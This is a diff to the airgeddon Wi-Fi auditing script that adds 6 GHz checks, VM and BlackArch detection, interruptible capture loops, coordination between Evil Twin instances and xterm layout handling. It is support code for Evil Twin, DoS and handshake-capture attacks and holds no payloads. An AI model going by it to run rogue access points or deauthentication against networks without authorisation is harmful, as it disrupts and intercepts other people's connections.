@@ -16640,6 +18163,9 @@ function et_dos_menu() {
 					language_strings "${language}" 316 "yellow"
 					language_strings "${language}" 115 "read"
 					if ! explore_for_targets_option "WPA"; then
+						return
+					fi
+					if ! check_6ghz_thirdparty_tools_compatibility; then
 						return
 					fi
 				fi
@@ -16675,6 +18201,9 @@ function et_dos_menu() {
 					if ! explore_for_targets_option "WPA"; then
 						return
 					fi
+					if ! check_6ghz_thirdparty_tools_compatibility; then
+						return
+					fi
 				fi
 
 				if [[ "${et_mode}" = "et_captive_portal" ]] || [[ -n "${enterprise_mode}" ]]; then
@@ -16708,6 +18237,9 @@ function et_dos_menu() {
 					if ! explore_for_targets_option "WPA"; then
 						return
 					fi
+					if ! check_6ghz_thirdparty_tools_compatibility; then
+						return
+					fi
 				fi
 
 				if [[ "${et_mode}" = "et_captive_portal" ]] || [[ -n "${enterprise_mode}" ]]; then
@@ -16735,6 +18267,12 @@ function et_dos_menu() {
 					language_strings "${language}" 316 "yellow"
 					language_strings "${language}" 115 "read"
 					if ! explore_for_targets_option "WPA" "" "secondary"; then
+						return
+					fi
+					if ! check_6ghz_thirdparty_tools_compatibility; then
+						return
+					fi
+					if ! check_6ghz_thirdparty_tools_compatibility "secondary"; then
 						return
 					fi
 
@@ -16872,9 +18410,16 @@ function credits_option() {
 	language_strings "${language}" 85 "pink"
 	language_strings "${language}" 107 "pink"
 	language_strings "${language}" 421 "pink"
+	language_strings "${language}" 227 "pink"
 	echo
 	language_strings "${language}" 702 "blue"
-	for i in "${sponsors[@]}"; do
+	for i in "${current_sponsors[@]}"; do
+		echo -ne "${pink_color}\"${i}\" ${normal_color}"
+	done
+	echo
+	echo
+	language_strings "${language}" 853 "blue"
+	for i in "${past_sponsors[@]}"; do
 		echo -ne "${pink_color}\"${i}\" ${normal_color}"
 	done
 	echo
@@ -17073,7 +18618,7 @@ function exit_script_option() {
 		fi
 	fi
 
-	if [ "${nm_processes_killed}" -eq 1 ]; then
+	if [ "${nm_processes_killed}" -eq 1 ] && is_last_airgeddon_instance; then
 		action_on_exit_taken=1
 		language_strings "${language}" 168 "multiline"
 		eval "${networkmanager_cmd} > /dev/null 2>&1"
@@ -17131,15 +18676,15 @@ function hardcore_exit() {
 		ifacemode="Managed"
 	fi
 
-	if [ "${nm_processes_killed}" -eq 1 ]; then
+	if [ "${nm_processes_killed}" -eq 1 ] && is_last_airgeddon_instance; then
 		eval "${networkmanager_cmd} > /dev/null 2>&1"
 	fi
-
-	clean_tmpfiles "exit_script"
 
 	if [ "${routing_modified}" -eq 1 ]; then
 		clean_routing_rules
 	fi
+
+	clean_tmpfiles "exit_script"
 
 	if [[ "${spoofed_mac}" -eq 1 ]] && [[ "${ifacemode}" = "Managed" ]]; then
 		language_strings "${language}" 418 "multiline"
@@ -17169,6 +18714,122 @@ function time_loop() {
 		echo -ne "."
 		sleep 0.035
 	done
+}
+
+#Interruptible wait for the timed capture launchers, ending on timeout, on a closed capture window or on a Ctrl-C / Ctrl-Z
+function interruptible_capture_wait() {
+
+	debug_print
+
+	local capture_seconds="${1}"
+	local capture_kill_pid="${2}"
+	local capture_tmux_window="${3}"
+	local capture_watch_pid="${4}"
+	local capture_cleanup_mode="${5:-}"
+	local elapsed=0
+	local watch_active=0
+	local trapped_signal
+	local capture_aborted
+
+	capture_watch_pid="${capture_watch_pid%%$'\n'*}"
+	if [ -n "${capture_watch_pid}" ]; then
+		watch_active=1
+	fi
+
+	abort_capture=0
+	trap 'abort_capture=1' INT SIGTSTP
+
+	while [ "${elapsed}" -lt "${capture_seconds}" ]; do
+		if [ "${abort_capture}" -eq 1 ]; then
+			break
+		fi
+		if [ "${watch_active}" -eq 1 ] && ! kill -0 "${capture_watch_pid}" 2> /dev/null; then
+			break
+		fi
+		sleep 1
+		elapsed=$((elapsed + 1))
+	done
+	capture_aborted="${abort_capture}"
+
+	for trapped_signal in SIGINT SIGHUP INT SIGTSTP; do
+		trap "capture_traps ${trapped_signal}" "${trapped_signal}"
+	done
+
+	if [ "${capture_cleanup_mode}" = "process_tree" ]; then
+		kill_pid_and_children_recursive "${capture_kill_pid}" &> /dev/null
+	else
+		kill "${capture_kill_pid}" &> /dev/null
+	fi
+	if [ "${capture_aborted}" -eq 1 ]; then
+		if [ -n "${capture_watch_pid}" ]; then
+			kill "${capture_watch_pid}" &> /dev/null
+		fi
+		if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
+			kill_tmux_windows &> /dev/null
+		fi
+		return 1
+	else
+		if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ] && [ -n "${capture_tmux_window}" ]; then
+			kill_tmux_windows "${capture_tmux_window}" &> /dev/null
+		fi
+	fi
+	return 0
+}
+
+#Interruptible polling version of the capture-check loops, ending on success, on timeout, on a closed capture window or on a Ctrl-C / Ctrl-Z
+function interruptible_capture_poll() {
+
+	debug_print
+
+	local poll_timeout="${1}"
+	local break_on_success="${2}"
+	local poll_worker_pid="${3}"
+	local poll_tmux_window="${4}"
+	shift 4
+	local time_counter=0
+	local watch_active=0
+	local check_rc
+	local trapped_signal
+
+	poll_worker_pid="${poll_worker_pid%%$'\n'*}"
+	if [ -n "${poll_worker_pid}" ]; then
+		watch_active=1
+	fi
+
+	abort_capture=0
+	trap 'abort_capture=1' INT SIGTSTP
+
+	while true; do
+		sleep 1
+		if [ "${abort_capture}" -eq 1 ]; then
+			break
+		fi
+		if [ "${watch_active}" -eq 1 ] && ! kill -0 "${poll_worker_pid}" 2> /dev/null; then
+			break
+		fi
+		time_counter=$((time_counter + 1))
+
+		if [ "$((time_counter % 5))" -eq 0 ]; then
+			"${@}"
+			check_rc=$?
+			if [ "${break_on_success}" -eq 1 ] && [ "${check_rc}" -eq 0 ]; then
+				break
+			fi
+		fi
+
+		if [ "${time_counter}" -ge "${poll_timeout}" ]; then
+			break
+		fi
+	done
+
+	for trapped_signal in SIGINT SIGHUP INT SIGTSTP; do
+		trap "capture_traps ${trapped_signal}" "${trapped_signal}"
+	done
+
+	kill "${poll_worker_pid}" &> /dev/null
+	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
+		tmux kill-window -t "${session_name}:${poll_tmux_window}" 2> /dev/null
+	fi
 }
 
 #Detect iptables/nftables
@@ -17441,6 +19102,66 @@ function validate_hashcat_pmkid_version() {
 		return 0
 	fi
 	return 1
+}
+
+#Detects if operating in a VM and detects VM vendor
+function vm_detection() {
+
+	debug_print
+
+	_readfile() { [ -r "${1}" ] && tr -d '\0' < "${1}"; }
+	_lowercase() { printf '%s' "$*" | tr '[:upper:]' '[:lower:]'; }
+
+	local mac
+	local dmi
+	dmi="$(_readfile /sys/class/dmi/id/product_name) $(_readfile /sys/class/dmi/id/sys_vendor) $(_readfile /sys/class/dmi/id/bios_vendor) $(_readfile /sys/class/dmi/id/board_vendor) $(_readfile /sys/class/dmi/id/chassis_vendor)"
+	dmi="${dmi,,}"
+
+	case "${dmi}" in
+		*virtualbox*|*innotek*gmbh*)
+			is_vm=1
+			vm_vendor="VirtualBox"
+		;;
+		*vmware*)
+			is_vm=1
+			vm_vendor="VMware"
+		;;
+		*kvm*|*qemu*|*bochs*|*"red hat"*|*rhev*)
+			is_vm=1
+			vm_vendor="Qemu"
+		;;
+	esac
+
+	if [[ "${is_vm}" -eq 0 ]] && grep -qiE 'hypervisor' /proc/cpuinfo 2>/dev/null; then
+		is_vm=1
+	fi
+
+	if [[ "${is_vm}" -eq 1 ]] && [[ "${vm_vendor}" = "" ]]; then
+		for f in /sys/class/net/*/address; do
+			[ -e "$f" ] || continue
+			mac=$(cat "$f" 2>/dev/null | tr '[:lower:]' '[:upper:]')
+			case "${mac}" in
+				08:00:27:*)
+					vm_vendor="VirtualBox"
+					break
+				;;
+				00:05:69:*|00:0C:29:*|00:1C:14:*|00:50:56:*)
+					vm_vendor="VMware"
+					break
+				;;
+				52:54:00:*)
+					vm_vendor="Qemu"
+					break
+				;;
+			esac
+		done
+	fi
+
+	if [ "${is_vm}" -eq 1 ]; then
+		return 0
+	else
+		return 1
+	fi
 }
 
 #Set the script folder var if necessary
@@ -17747,7 +19468,15 @@ function detect_distro_phase2() {
 	debug_print
 
 	if [ "${distro}" = "Unknown Linux" ]; then
-		if [ -f "${osversionfile_dir}centos-release" ]; then
+		if [ -f "${osversionfile_dir}os-release" ]; then
+			extra_os_info="$(grep "PRETTY_NAME" < "${osversionfile_dir}os-release")"
+		fi
+		if [ -f "${osversionfile_dir}issue" ]; then
+			extra_os_info2="$(grep -i "blackarch" < "${osversionfile_dir}issue")"
+		fi
+		if [[ "${extra_os_info}" =~ [Bb]lack[Aa]rch ]] || [[ "${extra_os_info2}" =~ [Bb]lack[Aa]rch ]]; then
+			distro="BlackArch"
+		elif [ -f "${osversionfile_dir}centos-release" ]; then
 			distro="CentOS"
 		elif [ -f "${osversionfile_dir}fedora-release" ]; then
 			distro="Fedora"
@@ -17989,6 +19718,72 @@ function check_if_kill_needed() {
 	fi
 }
 
+#Determine if airmon check kill should be executed
+function should_run_airmon_check_kill() {
+
+	debug_print
+
+	local check_mode
+	check_mode="${1:-legacy}"
+
+	if is_other_evil_twin_instance_running; then
+		return 1
+	fi
+
+	if "${AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING:-true}"; then
+		if [ "${check_mode}" = "evil_twin" ]; then
+			return 0
+		fi
+
+		if [ "${check_kill_needed}" -eq 1 ]; then
+			return 0
+		fi
+	fi
+
+	return 1
+}
+
+#Check if another Evil Twin instance is running
+function is_other_evil_twin_instance_running() {
+
+	debug_print
+
+	local agpid=""
+	local etset=""
+
+	readarray -t AIRGEDDON_PIDS 2> /dev/null < <(cat < "${system_tmpdir}${ag_orchestrator_file}" 2> /dev/null)
+	for item in "${AIRGEDDON_PIDS[@]}"; do
+		if [[ "${item}" =~ ^([0-9]+):et([01]):rs(-|[01]):main_iface=[^:]+:main_phy=[^:]+:secondary_iface=[^:]+:secondary_phy=[^:]+$ ]]; then
+			agpid="${BASH_REMATCH[1]}"
+			etset="${BASH_REMATCH[2]}"
+			if [[ "${agpid}" != "${agpid_to_use}" ]] && [[ "${etset}" -eq 1 ]] && ps -p "${agpid}" > /dev/null 2>&1; then
+				return 0
+			fi
+		fi
+	done
+
+	return 1
+}
+
+#Run airmon check kill if needed
+function run_airmon_check_kill() {
+
+	debug_print
+
+	local check_mode
+	local message_mode
+	check_mode="${1:-legacy}"
+	message_mode="${2:-no_message}"
+
+	if should_run_airmon_check_kill "${check_mode}"; then
+		if [ "${message_mode}" = "show_message" ]; then
+			language_strings "${language}" 19 "blue"
+		fi
+		${airmon} check kill > /dev/null 2>&1
+		nm_processes_killed=1
+	fi
+}
+
 #Do some checks for some general configuration
 function general_checkings() {
 
@@ -18006,6 +19801,11 @@ function general_checkings() {
 		else
 			echo -e "${yellow_color}${distro} Linux${normal_color}"
 		fi
+	fi
+
+	if vm_detection; then
+		echo
+		language_strings "${language}" 803 "yellow"
 	fi
 
 	check_compatibility
@@ -18527,7 +20327,6 @@ function initialize_script_settings() {
 	routing_modified=0
 	spoofed_mac=0
 	mac_spoofing_desired=0
-	dhcpd_path_changed=0
 	xratio=6.2
 	yratio=13.9
 	ywindow_edge_lines=2
@@ -18544,6 +20343,7 @@ function initialize_script_settings() {
 	hcx_conversion_needed=0
 	xterm_ok=1
 	graphics_system=""
+	dynamic_xterm_layout=0
 	interface_airmon_compatible=1
 	secondary_interface_airmon_compatible=1
 	declare -gA wps_data_array
@@ -18569,6 +20369,9 @@ function initialize_script_settings() {
 	standard_80211ac=0
 	standard_80211ax=0
 	standard_80211be=0
+	wifi_standard_short=""
+	is_vm=0
+	vm_vendor=""
 }
 
 #Detect graphics system
@@ -18638,6 +20441,103 @@ function detect_screen_resolution() {
 	[[ ${resolution} =~ ^([0-9]{3,4})x(([0-9]{3,4}))$ ]] && resolution_x="${BASH_REMATCH[1]}" && resolution_y="${BASH_REMATCH[2]}"
 }
 
+#Detect available xterm workarea
+function detect_xterm_workarea() {
+
+	debug_print
+
+	local current_desktop
+	local workarea_offset
+	local workarea_properties
+	local workarea_data
+	local -a workarea_values
+
+	workarea_x=0
+	workarea_y=0
+	workarea_width="${resolution_x}"
+	workarea_height="${resolution_y}"
+
+	current_desktop=$(LC_ALL=C xprop -root _NET_CURRENT_DESKTOP 2> /dev/null)
+	current_desktop="${current_desktop##*= }"
+	workarea_properties=$(LC_ALL=C xprop -root _NET_WORKAREA 2> /dev/null)
+	workarea_data="${workarea_properties##*= }"
+	workarea_data="${workarea_data//,/ }"
+	read -r -a workarea_values <<< "${workarea_data}"
+
+	if [[ "${current_desktop}" =~ ^[0-9]+$ ]] && [ "${#workarea_values[@]}" -ge $(((current_desktop + 1) * 4)) ]; then
+		workarea_offset=$((current_desktop * 4))
+	elif [ "${#workarea_values[@]}" -ge 4 ]; then
+		workarea_offset=0
+	fi
+
+	if [[ "${workarea_offset}" =~ ^[0-9]+$ ]] && [[ "${workarea_values[workarea_offset]}" =~ ^-?[0-9]+$ ]] && [[ "${workarea_values[workarea_offset + 1]}" =~ ^-?[0-9]+$ ]] && [[ "${workarea_values[workarea_offset + 2]}" =~ ^[1-9][0-9]*$ ]] && [[ "${workarea_values[workarea_offset + 3]}" =~ ^[1-9][0-9]*$ ]]; then
+		workarea_x="${workarea_values[workarea_offset]}"
+		workarea_y="${workarea_values[workarea_offset + 1]}"
+		workarea_width="${workarea_values[workarea_offset + 2]}"
+		workarea_height="${workarea_values[workarea_offset + 3]}"
+	fi
+}
+
+#Detect xterm layout metrics if possible
+function detect_xterm_layout() {
+
+	debug_print
+
+	local xterm_layout_file
+	local xterm_layout_pid
+	local xterm_window_id
+	local xterm_properties
+	local counter
+
+	dynamic_xterm_layout=0
+	xterm_cell_width=""
+	xterm_cell_height=""
+	xterm_base_width=""
+	xterm_base_height=""
+	xterm_frame_left=""
+	xterm_frame_right=""
+	xterm_frame_top=""
+	xterm_frame_bottom=""
+
+	if hash xprop 2> /dev/null; then
+		if ! xterm_layout_file=$(mktemp "${system_tmpdir}ag.xterm_layout.XXXXXX" 2> /dev/null); then
+			return
+		fi
+
+		xterm -iconic -geometry 80x24+0+0 -T "airgeddon xterm layout calibration" -e bash -c 'printf "%s\n" "${WINDOWID}" > "${1}"; sleep 60' bash "${xterm_layout_file}" > /dev/null 2>&1 &
+		xterm_layout_pid=$!
+
+		for ((counter=0; counter<20; counter++)); do
+			[ -s "${xterm_layout_file}" ] && break
+			sleep 0.1
+		done
+
+		if [ -s "${xterm_layout_file}" ]; then
+			xterm_window_id=$(< "${xterm_layout_file}")
+			for ((counter=0; counter<20; counter++)); do
+				xterm_properties=$(LC_ALL=C xprop -id "${xterm_window_id}" WM_NORMAL_HINTS _NET_FRAME_EXTENTS 2> /dev/null)
+				[[ "${xterm_properties}" =~ program[[:blank:]]specified[[:blank:]]resize[[:blank:]]increment:[[:blank:]]([0-9]+)[[:blank:]]by[[:blank:]]([0-9]+) ]] && xterm_cell_width="${BASH_REMATCH[1]}" && xterm_cell_height="${BASH_REMATCH[2]}"
+				[[ "${xterm_properties}" =~ program[[:blank:]]specified[[:blank:]]base[[:blank:]]size:[[:blank:]]([0-9]+)[[:blank:]]by[[:blank:]]([0-9]+) ]] && xterm_base_width="${BASH_REMATCH[1]}" && xterm_base_height="${BASH_REMATCH[2]}"
+				[[ "${xterm_properties}" =~ _NET_FRAME_EXTENTS\(CARDINAL\)[[:blank:]]=[[:blank:]]([0-9]+),[[:blank:]]([0-9]+),[[:blank:]]([0-9]+),[[:blank:]]([0-9]+) ]] && xterm_frame_left="${BASH_REMATCH[1]}" && xterm_frame_right="${BASH_REMATCH[2]}" && xterm_frame_top="${BASH_REMATCH[3]}" && xterm_frame_bottom="${BASH_REMATCH[4]}"
+
+				if [[ "${xterm_cell_width}" =~ ^[1-9][0-9]*$ ]] && [[ "${xterm_cell_height}" =~ ^[1-9][0-9]*$ ]] && [[ "${xterm_base_width}" =~ ^[0-9]+$ ]] && [[ "${xterm_base_height}" =~ ^[0-9]+$ ]] && [[ "${xterm_frame_left}" =~ ^[0-9]+$ ]] && [[ "${xterm_frame_right}" =~ ^[0-9]+$ ]] && [[ "${xterm_frame_top}" =~ ^[0-9]+$ ]] && [[ "${xterm_frame_bottom}" =~ ^[0-9]+$ ]]; then
+					dynamic_xterm_layout=1
+					break
+				fi
+				sleep 0.1
+			done
+		fi
+
+		rm -f "${xterm_layout_file}" 2> /dev/null
+		kill "${xterm_layout_pid}" 2> /dev/null
+		wait "${xterm_layout_pid}" 2> /dev/null
+
+		if [ "${dynamic_xterm_layout}" -eq 1 ]; then
+			detect_xterm_workarea
+		fi
+	fi
+}
+
 #Set windows sizes and positions
 function set_windows_sizes() {
 
@@ -18646,6 +20546,11 @@ function set_windows_sizes() {
 	set_xsizes
 	set_ysizes
 	set_ypositions
+
+	if [ "${dynamic_xterm_layout}" -eq 1 ]; then
+		set_dynamic_window_geometries
+		return
+	fi
 
 	g1_topleft_window="${xwindow}x${ywindowhalf}+0+0"
 	g1_bottomleft_window="${xwindow}x${ywindowhalf}+0-0"
@@ -18687,10 +20592,75 @@ function set_windows_sizes() {
 	g6_right3="${xwindow}x${ywindowthird}-0-0"
 }
 
+#Set dynamic xterm window geometries
+function set_dynamic_window_geometries() {
+
+	debug_print
+
+	local left_position
+	local right_position
+	local top_position
+	local half_bottom_position
+	local third_middle_position
+	local third_bottom_position
+	local position
+	local counter
+	local -a seventh_positions
+
+	printf -v left_position "%+d" "${workarea_x}"
+	printf -v right_position "%+d" "$((workarea_x + workarea_width - xwindow_outer_width))"
+	printf -v top_position "%+d" "${workarea_y}"
+	printf -v half_bottom_position "%+d" "$((workarea_y + workarea_height - ywindowhalf_outer_height))"
+	printf -v third_middle_position "%+d" "$((workarea_y + workarea_height / 3))"
+	printf -v third_bottom_position "%+d" "$((workarea_y + workarea_height - ywindowthird_outer_height))"
+
+	for ((counter=0; counter<7; counter++)); do
+		printf -v position "%+d" "$((workarea_y + counter * workarea_height / 7))"
+		seventh_positions+=("${position}")
+	done
+
+	g1_topleft_window="${xwindow}x${ywindowhalf}${left_position}${top_position}"
+	g1_bottomleft_window="${xwindow}x${ywindowhalf}${left_position}${half_bottom_position}"
+	g1_topright_window="${xwindow}x${ywindowhalf}${right_position}${top_position}"
+	g1_bottomright_window="${xwindow}x${ywindowhalf}${right_position}${half_bottom_position}"
+
+	g2_stdleft_window="${xwindow}x${ywindowone}${left_position}${top_position}"
+	g2_stdright_window="${xwindow}x${ywindowone}${right_position}${top_position}"
+
+	g3_topleft_window="${xwindow}x${ywindowthird}${left_position}${top_position}"
+	g3_middleleft_window="${xwindow}x${ywindowthird}${left_position}${third_middle_position}"
+	g3_bottomleft_window="${xwindow}x${ywindowthird}${left_position}${third_bottom_position}"
+	g3_topright_window="${xwindow}x${ywindowhalf}${right_position}${top_position}"
+	g3_bottomright_window="${xwindow}x${ywindowhalf}${right_position}${half_bottom_position}"
+
+	g4_topleft_window="${xwindow}x${ywindowthird}${left_position}${top_position}"
+	g4_middleleft_window="${xwindow}x${ywindowthird}${left_position}${third_middle_position}"
+	g4_bottomleft_window="${xwindow}x${ywindowthird}${left_position}${third_bottom_position}"
+	g4_topright_window="${xwindow}x${ywindowthird}${right_position}${top_position}"
+	g4_middleright_window="${xwindow}x${ywindowthird}${right_position}${third_middle_position}"
+	g4_bottomright_window="${xwindow}x${ywindowthird}${right_position}${third_bottom_position}"
+
+	g5_left1="${xwindow}x${ywindowseventh}${left_position}${seventh_positions[0]}"
+	g5_left2="${xwindow}x${ywindowseventh}${left_position}${seventh_positions[1]}"
+	g5_left3="${xwindow}x${ywindowseventh}${left_position}${seventh_positions[2]}"
+	g5_left4="${xwindow}x${ywindowseventh}${left_position}${seventh_positions[3]}"
+	g5_left5="${xwindow}x${ywindowseventh}${left_position}${seventh_positions[4]}"
+	g5_left6="${xwindow}x${ywindowseventh}${left_position}${seventh_positions[5]}"
+	g5_left7="${xwindow}x${ywindowseventh}${left_position}${seventh_positions[6]}"
+	g5_topright_window="${xwindow}x${ywindowhalf}${right_position}${top_position}"
+	g5_bottomright_window="${xwindow}x${ywindowhalf}${right_position}${half_bottom_position}"
+}
+
 #Set sizes for x-axis
 function set_xsizes() {
 
 	debug_print
+
+	if [ "${dynamic_xterm_layout}" -eq 1 ]; then
+		xwindow=$(((workarea_width * 45 / 100 - xterm_base_width - xterm_frame_left - xterm_frame_right) / xterm_cell_width))
+		xwindow_outer_width=$((xwindow * xterm_cell_width + xterm_base_width + xterm_frame_left + xterm_frame_right))
+		return
+	fi
 
 	xtotal=$(awk -v n1="${resolution_x}" "BEGIN{print n1 / ${xratio}}")
 
@@ -18711,6 +20681,16 @@ function set_xsizes() {
 function set_ysizes() {
 
 	debug_print
+
+	if [ "${dynamic_xterm_layout}" -eq 1 ]; then
+		ywindowone=$(((workarea_height - xterm_base_height - xterm_frame_top - xterm_frame_bottom) / xterm_cell_height))
+		ywindowhalf=$(((workarea_height / 2 - xterm_base_height - xterm_frame_top - xterm_frame_bottom) / xterm_cell_height))
+		ywindowthird=$(((workarea_height / 3 - xterm_base_height - xterm_frame_top - xterm_frame_bottom) / xterm_cell_height))
+		ywindowseventh=$(((workarea_height / 7 - xterm_base_height - xterm_frame_top - xterm_frame_bottom) / xterm_cell_height))
+		ywindowhalf_outer_height=$((ywindowhalf * xterm_cell_height + xterm_base_height + xterm_frame_top + xterm_frame_bottom))
+		ywindowthird_outer_height=$((ywindowthird * xterm_cell_height + xterm_base_height + xterm_frame_top + xterm_frame_bottom))
+		return
+	fi
 
 	ytotal=$(awk -v n1="${resolution_y}" "BEGIN{print n1 / ${yratio}}")
 	if ! ytotaltmp=$(printf "%.0f" "${ytotal}" 2> /dev/null); then
@@ -18733,6 +20713,10 @@ function set_ypositions() {
 
 	debug_print
 
+	if [ "${dynamic_xterm_layout}" -eq 1 ]; then
+		return
+	fi
+
 	second_of_three_position=$((resolution_y / 3 + ywindow_edge_pixels))
 
 	second_of_four_position=$((resolution_y / 4 + ywindow_edge_pixels))
@@ -18753,6 +20737,9 @@ function recalculate_windows_sizes() {
 	debug_print
 
 	detect_screen_resolution
+	if [ "${dynamic_xterm_layout}" -eq 1 ]; then
+		detect_xterm_workarea
+	fi
 	set_windows_sizes
 }
 
@@ -18769,22 +20756,24 @@ function env_vars_initialization() {
 									"AIRGEDDON_SILENT_CHECKS" #5
 									"AIRGEDDON_PRINT_HINTS" #6
 									"AIRGEDDON_5GHZ_ENABLED" #7
-									"AIRGEDDON_FORCE_IPTABLES" #8
-									"AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING" #9
-									"AIRGEDDON_MDK_VERSION" #10
-									"AIRGEDDON_PLUGINS_ENABLED" #11
-									"AIRGEDDON_EVIL_TWIN_ESSID_STRIPPING" #12
-									"AIRGEDDON_DEVELOPMENT_MODE" #13
-									"AIRGEDDON_DEBUG_MODE" #14
-									"AIRGEDDON_WINDOWS_HANDLING" #15
+									"AIRGEDDON_6GHZ_ENABLED" #8
+									"AIRGEDDON_FORCE_IPTABLES" #9
+									"AIRGEDDON_FORCE_NETWORK_MANAGER_KILLING" #10
+									"AIRGEDDON_MDK_VERSION" #11
+									"AIRGEDDON_PLUGINS_ENABLED" #12
+									"AIRGEDDON_EVIL_TWIN_ESSID_STRIPPING" #13
+									"AIRGEDDON_EVIL_TWIN_SOUNDS" #14
+									"AIRGEDDON_DEVELOPMENT_MODE" #15
+									"AIRGEDDON_DEBUG_MODE" #16
+									"AIRGEDDON_WINDOWS_HANDLING" #17
 									)
 
 	declare -gA nonboolean_options_env_vars
-	nonboolean_options_env_vars["${ordered_options_env_vars[10]},default_value"]="mdk4" #mdk_version
-	nonboolean_options_env_vars["${ordered_options_env_vars[15]},default_value"]="xterm" #windows_handling
+	nonboolean_options_env_vars["${ordered_options_env_vars[11]},default_value"]="mdk4" #mdk_version
+	nonboolean_options_env_vars["${ordered_options_env_vars[17]},default_value"]="xterm" #windows_handling
 
-	nonboolean_options_env_vars["${ordered_options_env_vars[10]},rcfile_text"]="#Available values: mdk3, mdk4 - Define which mdk version is going to be used - Default value ${nonboolean_options_env_vars[${ordered_options_env_vars[10]},'default_value']}"
-	nonboolean_options_env_vars["${ordered_options_env_vars[15]},rcfile_text"]="#Available values: xterm, tmux - Define the needed tool to be used for windows handling - Default value ${nonboolean_options_env_vars[${ordered_options_env_vars[14]},'default_value']}"
+	nonboolean_options_env_vars["${ordered_options_env_vars[11]},rcfile_text"]="#Available values: mdk3, mdk4 - Define which mdk version is going to be used - Default value ${nonboolean_options_env_vars[${ordered_options_env_vars[11]},'default_value']}"
+	nonboolean_options_env_vars["${ordered_options_env_vars[17]},rcfile_text"]="#Available values: xterm, tmux - Define the needed tool to be used for windows handling - Default value ${nonboolean_options_env_vars[${ordered_options_env_vars[17]},'default_value']}"
 
 	declare -gA boolean_options_env_vars
 	boolean_options_env_vars["${ordered_options_env_vars[0]},default_value"]="true" #auto_update
@@ -18795,12 +20784,14 @@ function env_vars_initialization() {
 	boolean_options_env_vars["${ordered_options_env_vars[5]},default_value"]="false" #silent_checks
 	boolean_options_env_vars["${ordered_options_env_vars[6]},default_value"]="true" #print_hints
 	boolean_options_env_vars["${ordered_options_env_vars[7]},default_value"]="true" #5ghz_enabled
-	boolean_options_env_vars["${ordered_options_env_vars[8]},default_value"]="false" #force_iptables
-	boolean_options_env_vars["${ordered_options_env_vars[9]},default_value"]="true" #force_network_manager_killing
-	boolean_options_env_vars["${ordered_options_env_vars[11]},default_value"]="true" #plugins_enabled
-	boolean_options_env_vars["${ordered_options_env_vars[12]},default_value"]="true" #evil_twin_essid_stripping
-	boolean_options_env_vars["${ordered_options_env_vars[13]},default_value"]="false" #development_mode
-	boolean_options_env_vars["${ordered_options_env_vars[14]},default_value"]="false" #debug_mode
+	boolean_options_env_vars["${ordered_options_env_vars[8]},default_value"]="true" #6ghz_enabled
+	boolean_options_env_vars["${ordered_options_env_vars[9]},default_value"]="false" #force_iptables
+	boolean_options_env_vars["${ordered_options_env_vars[10]},default_value"]="true" #force_network_manager_killing
+	boolean_options_env_vars["${ordered_options_env_vars[12]},default_value"]="true" #plugins_enabled
+	boolean_options_env_vars["${ordered_options_env_vars[13]},default_value"]="true" #evil_twin_essid_stripping
+	boolean_options_env_vars["${ordered_options_env_vars[14]},default_value"]="true" #evil_twin_sounds
+	boolean_options_env_vars["${ordered_options_env_vars[15]},default_value"]="false" #development_mode
+	boolean_options_env_vars["${ordered_options_env_vars[16]},default_value"]="false" #debug_mode
 
 	boolean_options_env_vars["${ordered_options_env_vars[0]},rcfile_text"]="#Enabled true / Disabled false - Auto update feature (it has no effect on development mode) - Default value ${boolean_options_env_vars[${ordered_options_env_vars[0]},'default_value']}"
 	boolean_options_env_vars["${ordered_options_env_vars[1]},rcfile_text"]="#Enabled true / Disabled false - Skip intro (it has no effect on development mode) - Default value ${boolean_options_env_vars[${ordered_options_env_vars[1]},'default_value']}"
@@ -18810,12 +20801,14 @@ function env_vars_initialization() {
 	boolean_options_env_vars["${ordered_options_env_vars[5]},rcfile_text"]="#Enabled true / Disabled false - Dependencies, root and bash version checks are done silently (it has no effect on development mode) - Default value ${boolean_options_env_vars[${ordered_options_env_vars[5]},'default_value']}"
 	boolean_options_env_vars["${ordered_options_env_vars[6]},rcfile_text"]="#Enabled true / Disabled false - Print help hints on menus - Default value ${boolean_options_env_vars[${ordered_options_env_vars[6]},'default_value']}"
 	boolean_options_env_vars["${ordered_options_env_vars[7]},rcfile_text"]="#Enabled true / Disabled false - Enable 5Ghz support (it has no effect if your cards are not 5Ghz compatible cards) - Default value ${boolean_options_env_vars[${ordered_options_env_vars[7]},'default_value']}"
-	boolean_options_env_vars["${ordered_options_env_vars[8]},rcfile_text"]="#Enabled true / Disabled false - Force to use iptables instead of nftables (it has no effect if nftables are not present) - Default value ${boolean_options_env_vars[${ordered_options_env_vars[8]},'default_value']}"
-	boolean_options_env_vars["${ordered_options_env_vars[9]},rcfile_text"]="#Enabled true / Disabled false - Force to kill Network Manager before launching Evil Twin attacks - Default value ${boolean_options_env_vars[${ordered_options_env_vars[9]},'default_value']}"
-	boolean_options_env_vars["${ordered_options_env_vars[11]},rcfile_text"]="#Enabled true / Disabled false - Enable plugins system - Default value ${boolean_options_env_vars[${ordered_options_env_vars[11]},'default_value']}"
-	boolean_options_env_vars["${ordered_options_env_vars[12]},rcfile_text"]="#Enabled true / Disabled false - Enable ESSID stripping during Evil Twin attacks - Default value ${boolean_options_env_vars[${ordered_options_env_vars[12]},'default_value']}"
-	boolean_options_env_vars["${ordered_options_env_vars[13]},rcfile_text"]="#Enabled true / Disabled false - Development mode for faster development skipping intro and all initial checks - Default value ${boolean_options_env_vars[${ordered_options_env_vars[13]},'default_value']}"
-	boolean_options_env_vars["${ordered_options_env_vars[14]},rcfile_text"]="#Enabled true / Disabled false - Debug mode for development printing debug information - Default value ${boolean_options_env_vars[${ordered_options_env_vars[14]},'default_value']}"
+	boolean_options_env_vars["${ordered_options_env_vars[8]},rcfile_text"]="#Enabled true / Disabled false - Enable 6Ghz support (it has no effect if your cards are not 6Ghz compatible cards) - Default value ${boolean_options_env_vars[${ordered_options_env_vars[8]},'default_value']}"
+	boolean_options_env_vars["${ordered_options_env_vars[9]},rcfile_text"]="#Enabled true / Disabled false - Force to use iptables instead of nftables (it has no effect if nftables are not present) - Default value ${boolean_options_env_vars[${ordered_options_env_vars[9]},'default_value']}"
+	boolean_options_env_vars["${ordered_options_env_vars[10]},rcfile_text"]="#Enabled true / Disabled false - Force to kill Network Manager before launching Evil Twin attacks - Default value ${boolean_options_env_vars[${ordered_options_env_vars[10]},'default_value']}"
